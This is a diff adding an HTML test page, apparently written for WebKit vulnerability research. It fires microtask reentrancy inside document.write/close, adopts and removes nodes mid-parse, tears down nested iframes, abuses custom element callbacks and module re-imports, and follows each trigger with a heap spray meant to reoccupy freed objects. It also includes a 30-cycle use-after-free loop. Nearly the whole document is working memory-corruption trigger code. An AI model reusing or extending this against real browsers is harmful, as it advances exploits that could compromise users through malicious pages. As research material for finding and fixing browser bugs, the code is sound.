@@ -1,90 +1,745 @@
-
 <!DOCTYPE html>
-<html>
+<html lang="pt-BR">
 <head>
-<meta charset="utf-8">
-<title>HTMLScriptRunner Reentrancy</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>WebKit Microtask Reentrancy -> Deep UAF v3</title>
 <style>
-body { font: 14px Arial; }
-pre { white-space: pre-wrap; }
+  :root {
+    --bg: #090d12;
+    --border: #2b3543;
+    --text: #d0d7de;
+    --accent: #58a6ff;
+    --pass: #3fb950;
+    --fail: #f85149;
+    --warn: #d29922;
+  }
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: monospace, sans-serif;
+    margin: 0;
+    padding: 16px;
+    line-height: 1.38;
+  }
+  h1 { color: var(--accent); font-size: 1.2rem; margin: 0 0 10px 0; }
+  .warning {
+    background: #3a1414;
+    border: 1px solid var(--fail);
+    color: #ffb4b4;
+    padding: 10px;
+    border-radius: 6px;
+    margin-bottom: 12px;
+    font-size: 0.84rem;
+  }
+  .controls {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    margin-bottom: 12px;
+  }
+  button {
+    background: #1c2430;
+    color: var(--text);
+    border: 1px solid var(--border);
+    padding: 9px 12px;
+    border-radius: 6px;
+    cursor: pointer;
+    font-family: inherit;
+    font-size: 0.8rem;
+    text-align: left;
+    transition: 0.12s;
+  }
+  button:hover { border-color: var(--accent); background: #263140; }
+  button.all { background: #1f6feb; border-color: #58a6ff; color: #fff; font-weight: bold; }
+  button.danger { border-color: var(--fail); color: #ffa198; }
+  button.danger:hover { background: #da3633; color: #fff; }
+  button.mod { border-color: #d29922; color: #f2cc60; }
+  button.ce { border-color: #a371f7; color: #d2a8ff; }
+  .grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+    gap: 8px;
+    margin-bottom: 12px;
+  }
+  .console-box {
+    background: #010409;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 12px;
+    height: 360px;
+    overflow-y: auto;
+    font-size: 0.79rem;
+    white-space: pre-wrap;
+  }
+  .log-line { margin-bottom: 4px; }
+  .log-pass { color: var(--pass); }
+  .log-fail { color: var(--fail); font-weight: bold; }
+  .log-warn { color: var(--warn); }
+  .log-info { color: var(--accent); }
+  iframe { display: none; }
 </style>
 </head>
 <body>
 
-<h3>HTMLScriptRunner - Cross Document Adoption</h3>
-<button onclick="runTest()">Run test</button>
-<pre id="log">Ready.</pre>
+<h1>WebKit Microtask Reentrancy → Deep UAF Battery v3 (Parser + Modules + CE Queue + GC)</h1>
+
+<div class="warning">
+  <strong>FOCO:</strong> Alvos de memória interna assumindo não-reentrância: <code>HTMLConstructionSite</code> (foster parenting/tabelas/select), <code>ModuleLoader</code> (re-import dentro de <code>close()</code>), <code>CustomElementReactionQueue/PendingUpgrade</code>, <code>ScriptRunner</code> ativo, <code>MutationObserver</code> e GC JSC forçado.
+</div>
+
+<div class="controls">
+  <button class="all" onclick="runAll()">▶ Executar Todos (Sequencial)</button>
+  <button onclick="clearConsole()">Limpar Console</button>
+  <button class="danger" onclick="runMassiveUafLoop()">💥 LOOP UAF PROFUNDO + GC (30 ciclos)</button>
+</div>
+
+<div class="grid" id="testButtons"></div>
+<div class="console-box" id="console"></div>
 
 <script>
-var logBox = document.getElementById("log");
-var scriptRan = false;
-var insideWrite = false;
-var destinationDocument = null;
+(function() {
+  const consoleEl = document.getElementById('console');
+  const buttonsEl = document.getElementById('testButtons');
 
-function log(message) {
-    logBox.textContent += "\n" + message;
-}
+  function log(msg, cls) {
+    var div = document.createElement('div');
+    div.className = 'log-line ' + (cls || 'log-info');
+    var d = new Date();
+    var ts = ('0'+d.getHours()).slice(-2)+':'+('0'+d.getMinutes()).slice(-2)+':'+('0'+d.getSeconds()).slice(-2);
+    div.textContent = '[' + ts + '] ' + msg;
+    consoleEl.appendChild(div);
+    consoleEl.scrollTop = consoleEl.scrollHeight;
+  }
 
-function runTest() {
-    logBox.textContent = "Starting HTMLScriptRunner test...";
+  window.clearConsole = function() { consoleEl.innerHTML = ''; };
 
-    scriptRan = false;
-    insideWrite = true;
+  function createSandboxIframe() {
+    var iframe = document.createElement('iframe');
+    iframe.style.width = '0px';
+    iframe.style.height = '0px';
+    iframe.style.border = '0';
+    iframe.style.display = 'none';
+    document.body.appendChild(iframe);
+    var win = iframe.contentWindow;
+    var doc = win.document;
+    doc.open();
+    return { iframe: iframe, doc: doc, win: win };
+  }
 
-    var sourceFrame = document.createElement("iframe");
-    var destinationFrame = document.createElement("iframe");
+  function destroyIframe(iframe) {
+    try {
+      if (iframe && iframe.parentNode) iframe.parentNode.removeChild(iframe);
+    } catch (e) {}
+  }
 
-    document.body.appendChild(sourceFrame);
-    document.body.appendChild(destinationFrame);
+  // GC / Heap Spray multi-bucket (atinge HTMLStackItem, Element, ReactionQueue, Wrapper, Strings)
+  function multiBucketSpray(rounds, seed) {
+    var refs = [];
+    var i, j;
+    for (i = 0; i < rounds; i++) {
+      // Blocos pequenos/médios (32B - 4KB)
+      var ab1 = new ArrayBuffer(64 + (i % 16) * 32);
+      var v1 = new Uint32Array(ab1);
+      for (j = 0; j < v1.length; j += 4) v1[j] = (seed + i) >>> 0;
 
-    var sourceDocument = sourceFrame.contentDocument;
-    var sourceWindow = sourceFrame.contentWindow;
-    destinationDocument = destinationFrame.contentDocument;
+      var ab2 = new ArrayBuffer(512 + (i % 8) * 256);
+      var v2 = new Uint8Array(ab2);
+      for (j = 0; j < v2.length; j += 64) v2[j] = (seed + i) & 0xff;
 
-    sourceWindow.queueMicrotask(function() {
-        log("Microtask reached");
-        log("Inside synchronous write: " + insideWrite);
-        log("Original script already ran: " + scriptRan);
+      // Strings e objetos JS
+      var arr = new Array(16);
+      for (j = 0; j < 16; j++) arr[j] = 'B' + i + '_' + j + '_' + (seed % 255);
 
-        var script = sourceDocument.getElementById("moving-script");
+      // Nós DOM (para reocupar ContainerNode / HTMLStackItem / Element)
+      var domRef = null;
+      if ((i & 7) === 0) {
+        var d = document.createElement('div');
+        d.innerHTML = '<table><tr><td><x-spray></x-spray></td></tr></table>';
+        domRef = d;
+      }
+      refs.push({ ab1: ab1, v1: v1, ab2: ab2, arr: arr, dom: domRef });
+    }
+    refs.length = 0;
+    refs = null;
+    if (typeof window.gc === 'function') {
+      try { window.gc(); } catch (e) {}
+    }
+  }
 
-        log("Parser script found: " + !!script);
-
-        if (script) {
-            destinationDocument.adoptNode(script);
-            destinationDocument.body.appendChild(script);
-
-            log("Script adopted into destination document");
+  // =========================================================================
+  // BATERIA V3
+  // =========================================================================
+  var TESTS = [
+    // 1. Module re-import inside document.close() (log original do commit)
+    {
+      name: "C1. [MODULE] re-import() resolvido DENTRO de document.close() + destroy/GC",
+      cls: "mod",
+      fn: function testModuleReimportClose() {
+        if (typeof Blob === 'undefined' || typeof URL === 'undefined' || !URL.createObjectURL) {
+          log('SKIP [' + this.name + ']: Blob/URL indisponível.', 'log-warn');
+          return null;
         }
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        var reentered = false;
 
-        sourceFrame.remove();
+        try {
+          var modCode = 'export var token = "MOD_" + Math.random();';
+          var blob = new Blob([modCode], { type: 'application/javascript' });
+          var url = URL.createObjectURL(blob);
 
-        log("Original iframe removed");
-    });
+          win.__modResolvedInClose = false;
+          win.__closeDoneMod = false;
 
-    sourceDocument.open();
+          doc.write(
+            '<script>' +
+            'window.__import1 = false;' +
+            'window.__import2Reentered = false;' +
+            'Promise.resolve().then(function() {' +
+            '  window.__import2Reentered = !window.__closeDoneMod;' +
+            '  if (!window.__closeDoneMod) {' +
+            '    try { document.open(); document.documentElement.innerHTML=""; } catch(e){}' +
+            '    try { window.frameElement && window.frameElement.remove(); } catch(e){}' +
+            '    import("' + url + '").then(function(m){ window.__modResolvedInClose = true; });' +
+            '  }' +
+            '});' +
+            'import("' + url + '").then(function(m){ window.__import1 = true; });' +
+            'document.write("<script>window.__written=1;<\\/script>");' +
+            '<\/script>'
+          );
 
-    sourceDocument.write(
-        "<!DOCTYPE html>" +
-        "<html><head></head><body>" +
-        "<script id='moving-script'>" +
-        "parent.scriptRan = true;" +
-        "parent.log('Parser script executed');" +
-        "parent.log('Executed in destination: ' +" +
-        "(document === parent.destinationDocument));" +
-        "<\/script>" +
-        "<p>Parser continuation</p>" +
-        "</body></html>"
-    );
+          doc.close();
+          win.__closeDoneMod = true;
+          reentered = win.__import2Reentered;
 
-    sourceDocument.close();
+          if (reentered) {
+            multiBucketSpray(140, 0x1111);
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: Microtask rodou dentro de close() e re-executou import() após open()/remoção do frame (igual ao log "re-import resolved inside document.close(): true").', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: import() não reentrou dentro de close().', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          try { URL.revokeObjectURL(url); } catch (e) {}
+          destroyIframe(iframe);
+        }
+      }
+    },
 
-    insideWrite = false;
+    // 2. HTMLConstructionSite: open elements stack + foster parenting (table) wiped in microtask
+    {
+      name: "C2. [PARSER] Tabela / Foster Parenting aberta + wipe/open() na microtask",
+      cls: "danger",
+      fn: function testParserFosterParentUaf() {
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        var reentered = false;
 
-    log("Original document.write/document.close returned");
-    log("Final scriptRan: " + scriptRan);
-}
+        try {
+          // document.write com tabela/foster parenting aberta (sem fechar tags) para manter HTMLConstructionSite stack ativa
+          doc.write(
+            '<table id="t"><tr><td id="td1">A' +
+            '<script>' +
+            'window.__fosterReentered = false;' +
+            'Promise.resolve().then(function() {' +
+            '  window.__fosterReentered = !window.__fosterDone;' +
+            '  try {' +
+            '    var t = document.getElementById("t");' +
+            '    if (t) { document.adoptNode(t); t.innerHTML = ""; t.remove(); }' +
+            '    document.open();' +
+            '    document.write("<table><tr><td>NEW");' +
+            '  } catch(e) {}' +
+            '});' +
+            'document.write("<span id=\\"foster\\">F</span>");' +
+            '<\/script>'
+          );
+          doc.close();
+          win.__fosterDone = true;
+          reentered = win.__fosterReentered;
+
+          if (reentered) {
+            multiBucketSpray(150, 0x2222);
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: DOM/tabela adotada e removida + document.open() durante parsing de foster parenting!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem reentrância no parser de tabela.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+
+    // 3. Custom Element PendingUpgrade + reentrant customElements.upgrade() / cloneNode / adoptNode
+    {
+      name: "C3. [CE] customElements.upgrade() reentrante + clone/adopt antes do constructor",
+      cls: "ce",
+      fn: function testCeReentrantUpgrade() {
+        if (typeof customElements === 'undefined') {
+          log('SKIP [' + this.name + ']: customElements indisponível.', 'log-warn');
+          return null;
+        }
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        var reentered = false;
+
+        try {
+          doc.write(
+            '<script>' +
+            'window.__ceUpCtor = 0;' +
+            'window.__ceUpReentered = false;' +
+            'class XQueueUaf extends HTMLElement {' +
+            '  constructor() {' +
+            '    super();' +
+            '    window.__ceUpCtor++;' +
+            '    try {' +
+            '      var c = this.cloneNode(true);' +
+            '      document.adoptNode(c);' +
+            '      this.remove();' +
+            '    } catch(e){}' +
+            '  }' +
+            '}' +
+            'customElements.define("x-queue-uaf", XQueueUaf);' +
+            'Promise.resolve().then(function() {' +
+            '  if (window.__ceUpCtor === 0) {' +
+            '    window.__ceUpReentered = true;' +
+            '    try {' +
+            '      var els = document.querySelectorAll("x-queue-uaf");' +
+            '      var i;' +
+            '      for (i = 0; i < els.length; i++) {' +
+            '        try { customElements.upgrade(els[i]); } catch(e){}' +
+            '        try { document.adoptNode(els[i]); } catch(e){}' +
+            '      }' +
+            '      document.documentElement.innerHTML = "";' +
+            '    } catch(e){}' +
+            '  }' +
+            '});' +
+            'document.write("<x-queue-uaf id=\\"q1\\">P1</x-queue-uaf><x-queue-uaf id=\\"q2\\">P2</x-queue-uaf>");' +
+            '<\/script>'
+          );
+          doc.close();
+          reentered = win.__ceUpReentered;
+
+          if (reentered) {
+            multiBucketSpray(160, 0x3333);
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: customElements.upgrade()+adoptNode() executados ANTES do constructor do parser (CtorCount=' + win.__ceUpCtor + ')!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem upgrade reentrante prematuro.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+
+    // 4. Custom Element callbacks mutating attributes/children + JSC GC pressure
+    {
+      name: "C4. [CE+GC] attributeChangedCallback / connectedCallback recursivo + GC JSC",
+      cls: "ce",
+      fn: function testCeCallbackGcUaf() {
+        if (typeof customElements === 'undefined') {
+          log('SKIP [' + this.name + ']: customElements indisponível.', 'log-warn');
+          return null;
+        }
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+
+        try {
+          doc.write(
+            '<script>' +
+            'window.__cbCount = 0;' +
+            'window.__cbReentered = false;' +
+            'class XCbUaf extends HTMLElement {' +
+            '  static get observedAttributes() { return ["data-k"]; }' +
+            '  attributeChangedCallback(name, oldV, newV) {' +
+            '    window.__cbCount++;' +
+            '    if (window.__cbCount < 20) {' +
+            '      try { this.setAttribute("data-k", String(window.__cbCount)); } catch(e){}' +
+            '      try { this.innerHTML = "<span>x</span>"; } catch(e){}' +
+            '    }' +
+            '  }' +
+            '  connectedCallback() {' +
+            '    try { this.remove(); this.setAttribute("data-k", "conn"); } catch(e){}' +
+            '  }' +
+            '}' +
+            'customElements.define("x-cb-uaf", XCbUaf);' +
+            'Promise.resolve().then(function() {' +
+            '  if (window.__cbCount === 0) {' +
+            '    window.__cbReentered = true;' +
+            '    try {' +
+            '      var el = document.createElement("x-cb-uaf");' +
+            '      el.setAttribute("data-k", "pre");' +
+            '      document.adoptNode(el);' +
+            '      el.innerHTML = "<x-cb-uaf data-k=inner></x-cb-uaf>";' +
+            '      document.documentElement.innerHTML = "";' +
+            '    } catch(e){}' +
+            '  }' +
+            '});' +
+            'document.write("<x-cb-uaf id=\\"cb1\\" data-k=\\"init\\"></x-cb-uaf>");' +
+            '<\/script>'
+          );
+          doc.close();
+          multiBucketSpray(120, 0x4444);
+
+          if (win.__cbReentered) {
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: Microtask manipulou atributos/innerHTML de CE antes dos callbacks (cbCount=' + win.__cbCount + ') + GC spray.', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem reentrância em callbacks CE.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+
+    // 5. Active <script> element removed/adopted while ScriptRunner is on stack
+    {
+      name: "C5. [SCRIPT] Remoção/adoptNode do <script> ativo + document.open() na microtask",
+      cls: "danger",
+      fn: function testActiveScriptAdopt() {
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        var reentered = false;
+
+        try {
+          doc.write(
+            '<script id="s1">' +
+            'window.__scriptReentered = false;' +
+            'Promise.resolve().then(function() {' +
+            '  window.__scriptReentered = !window.__scriptDone;' +
+            '  try {' +
+            '    var s = document.getElementById("s1") || document.currentScript;' +
+            '    if (s) {' +
+            '      document.adoptNode(s);' +
+            '      if (s.parentNode) s.parentNode.removeChild(s);' +
+            '    }' +
+            '    document.open();' +
+            '    document.write("<script>window.__afterAdopt=1;<\\/script>");' +
+            '  } catch(e) {}' +
+            '});' +
+            'document.write("<script id=\\"s2\\">window.__s2=1;<\\/script>");' +
+            '<\/script>'
+          );
+          doc.close();
+          win.__scriptDone = true;
+          reentered = win.__scriptReentered;
+
+          if (reentered) {
+            multiBucketSpray(150, 0x5555);
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: Nó <script> ativo foi adotado/removido e documento reaberto durante document.write()!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem reentrância em script ativo.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+
+    // 6. Nested iframe cascade destruction inside inner document.close()
+    {
+      name: "C6. [IFRAME] Destruição em cascata parent/child dentro de close() + GC",
+      cls: "danger",
+      fn: function testNestedIframeCascade() {
+        var outer = createSandboxIframe();
+        var outerFrame = outer.iframe, outerDoc = outer.doc, outerWin = outer.win;
+        var reentered = false;
+
+        try {
+          outerWin.__killAll = function() {
+            try {
+              outerFrame.src = 'about:blank';
+              destroyIframe(outerFrame);
+            } catch (e) {}
+            multiBucketSpray(160, 0x6666);
+          };
+
+          outerDoc.write(
+            '<iframe id="mid" style="display:none"></iframe>' +
+            '<script>' +
+            'var mid = document.getElementById("mid");' +
+            'var mdoc = mid.contentDocument;' +
+            'var mwin = mid.contentWindow;' +
+            'mdoc.open();' +
+            'mwin.__innerReentered = false;' +
+            'mdoc.write("' +
+              '<div id=\\"innerNode\\">I</div>' +
+              '<script>' +
+              'window.__innerReentered = !window.__innerCloseDone;' +
+              'Promise.resolve().then(function(){' +
+              '  try { document.documentElement.innerHTML=\\"\\"; } catch(e){}' +
+              '  try { if (typeof parent.__killAll === \\"function\\") parent.__killAll(); } catch(e){}' +
+              '  try { location.replace(\\"about:blank\\"); } catch(e){}' +
+              '});' +
+              '<\\/script>' +
+            '");' +
+            'mdoc.close();' +
+            'mwin.__innerCloseDone = true;' +
+            'window.__cascadeReentered = mwin.__innerReentered;' +
+            '<\/script>'
+          );
+          outerDoc.close();
+          reentered = outerWin.__cascadeReentered;
+
+          if (reentered) {
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: Iframe filho destruiu pai+filho sincronamente dentro do close() interno!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem cascata reentrante.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(outerFrame);
+        }
+      }
+    },
+
+    // 7. MutationObserver during document.write + template/select parser state corruption
+    {
+      name: "C7. [MO+SELECT] MutationObserver + <select>/<template> + open() na microtask",
+      cls: "danger",
+      fn: function testMutationObserverParserState() {
+        if (typeof MutationObserver === 'undefined') {
+          log('SKIP [' + this.name + ']: MutationObserver indisponível.', 'log-warn');
+          return null;
+        }
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        var reentered = false;
+
+        try {
+          doc.write(
+            '<select id="sel"><option id="opt">O1</option></select>' +
+            '<template id="tpl"><div id="inTpl">T</div></template>' +
+            '<script>' +
+            'window.__moReentered = false;' +
+            'var target = document.getElementById("sel");' +
+            'var mo = new MutationObserver(function() {' +
+            '  if (!window.__moDone) {' +
+            '    window.__moReentered = true;' +
+            '    try {' +
+            '      var tpl = document.getElementById("tpl");' +
+            '      if (tpl) tpl.content.appendChild(document.createElement("span"));' +
+            '      document.adoptNode(target);' +
+            '      document.open();' +
+            '      document.write("<select><option>REENTERED</option>");' +
+            '    } catch(e) {}' +
+            '  }' +
+            '});' +
+            'mo.observe(document.documentElement, { childList: true, subtree: true, attributes: true });' +
+            'Promise.resolve().then(function(){' +
+            '  if (!window.__moDone) {' +
+            '    window.__moReentered = true;' +
+            '    try {' +
+            '      target.innerHTML = "<option>X</option>";' +
+            '      var t = document.getElementById("tpl"); if (t) t.content.innerHTML = "";' +
+            '      document.open(); document.write("<div>WIPED</div>");' +
+            '    } catch(e){}' +
+            '  }' +
+            '});' +
+            'document.write("<option id=\\"opt2\\">O2</option>");' +
+            '<\/script>'
+          );
+          doc.close();
+          win.__moDone = true;
+          reentered = win.__moReentered;
+
+          if (reentered) {
+            multiBucketSpray(150, 0x7777);
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: MutationObserver/Promise reentrou no estado do parser <select>/<template> e chamou document.open()!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem reentrância em MO/select/template.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    },
+
+    // 8. form / frameset / base parser insertion modes + reentrant close/write
+    {
+      name: "C8. [PARSER STATE] <form>/<frameset> + write() aninhado dentro de close() + GC",
+      cls: "danger",
+      fn: function testFormFramesetStateCorruption() {
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        var reentered = false;
+
+        try {
+          doc.write(
+            '<form id="f1"><input name="a">' +
+            '<script>' +
+            'window.__formReentered = false;' +
+            'Promise.resolve().then(function() {' +
+            '  window.__formReentered = !window.__formDone;' +
+            '  try {' +
+            '    var f = document.getElementById("f1");' +
+            '    if (f) { document.adoptNode(f); f.innerHTML = ""; }' +
+            '    document.write("<form id=\\"f2\\"><input name=\\"b\\"></form>");' +
+            '    document.close();' +
+            '  } catch(e){}' +
+            '});' +
+            'document.write("<input name=\\"c\\">");' +
+            '<\/script>'
+          );
+          doc.close();
+          win.__formDone = true;
+          reentered = win.__formReentered;
+
+          if (reentered) {
+            multiBucketSpray(160, 0x8888);
+            log('REENTRANCY/UAF-TRIGGER [' + this.name + ']: Estado de <form>/parser mutado + write/close aninhado dentro de close()!', 'log-fail');
+            return false;
+          } else {
+            log('PASS [' + this.name + ']: Sem corrupção de estado de form.', 'log-pass');
+            return true;
+          }
+        } catch (e) {
+          log('CRASH/EXCEPTION [' + this.name + ']: ' + e, 'log-fail');
+          return false;
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+    }
+  ];
+
+  // Botões
+  TESTS.forEach(function(t) {
+    var btn = document.createElement('button');
+    btn.textContent = '▶ ' + t.name;
+    if (t.cls) btn.className = t.cls;
+    btn.onclick = function() {
+      log('--- Iniciando: ' + t.name + ' ---', 'log-info');
+      btn.disabled = true;
+      try {
+        t.fn.call(t);
+      } catch (e) {
+        log('UNCAUGHT/CRASH [' + t.name + ']: ' + e, 'log-fail');
+      } finally {
+        btn.disabled = false;
+      }
+    };
+    buttonsEl.appendChild(btn);
+  });
+
+  window.runAll = function() {
+    log('=== EXECUTANDO BATERIA V3 ===', 'log-info');
+    for (var i = 0; i < TESTS.length; i++) {
+      var t = TESTS[i];
+      log('--- Iniciando: ' + t.name + ' ---', 'log-info');
+      try {
+        t.fn.call(t);
+      } catch (e) {
+        log('UNCAUGHT/CRASH [' + t.name + ']: ' + e, 'log-fail');
+      }
+    }
+    log('=== BATERIA V3 CONCLUÍDA ===', 'log-info');
+  };
+
+  // Loop massivo focado em Module + CE + Parser + GC
+  window.runMassiveUafLoop = function() {
+    log('=== LOOP UAF PROFUNDO + GC (30 CICLOS) ===', 'log-fail');
+    var cycle = 0;
+
+    function nextCycle() {
+      cycle++;
+      var i;
+      for (i = 0; i < 3; i++) {
+        var sb = createSandboxIframe();
+        var iframe = sb.iframe, doc = sb.doc, win = sb.win;
+        try {
+          win.__kill = function() {
+            try {
+              iframe.src = 'about:blank';
+              destroyIframe(iframe);
+            } catch (e) {}
+            multiBucketSpray(60, 0x1000 + cycle);
+          };
+
+          doc.write(
+            '<table><tr><td>' +
+            '<script>' +
+            'try {' +
+            '  if (typeof customElements !== "undefined" && !window.__d) {' +
+            '    window.__d = true;' +
+            '    class XL extends HTMLElement {' +
+            '      constructor() {' +
+            '        super();' +
+            '        if (!window.__c) {' +
+            '          window.__c = true;' +
+            '          try { this.cloneNode(true); this.remove(); document.open(); document.write("<b>X</b>"); } catch(e){}' +
+            '        }' +
+            '      }' +
+            '    }' +
+            '    customElements.define("x-loop-uaf", XL);' +
+            '  }' +
+            '} catch(e){}' +
+            'Promise.resolve().then(function(){' +
+            '  try {' +
+            '    var t = document.querySelector("table");' +
+            '    if (t) { document.adoptNode(t); t.innerHTML=""; }' +
+            '    document.open();' +
+            '    document.write("<x-loop-uaf></x-loop-uaf>");' +
+            '    if (typeof window.__kill === "function") window.__kill();' +
+            '    location.replace("about:blank");' +
+            '  } catch(e){}' +
+            '});' +
+            'document.write("<x-loop-uaf id=\\"l1\\"></x-loop-uaf>");' +
+            '<\/script>'
+          );
+          doc.close();
+        } catch (e) {
+          log('CATCH ciclo ' + cycle + ': ' + e, 'log-warn');
+        } finally {
+          destroyIframe(iframe);
+        }
+      }
+
+      if (cycle % 5 === 0) log('Loop UAF: ciclo ' + cycle + '/30 concluído...', 'log-warn');
+      if (cycle < 30) {
+        setTimeout(nextCycle, 25);
+      } else {
+        log('=== LOOP UAF FINALIZADO ===', 'log-pass');
+      }
+    }
+    nextCycle();
+  };
+
+  log('Bateria v3 pronta (foco em UAF interno + Module/CE/Parser/GC).', 'log-info');
+})();
 </script>
-
 </body>
 </html>
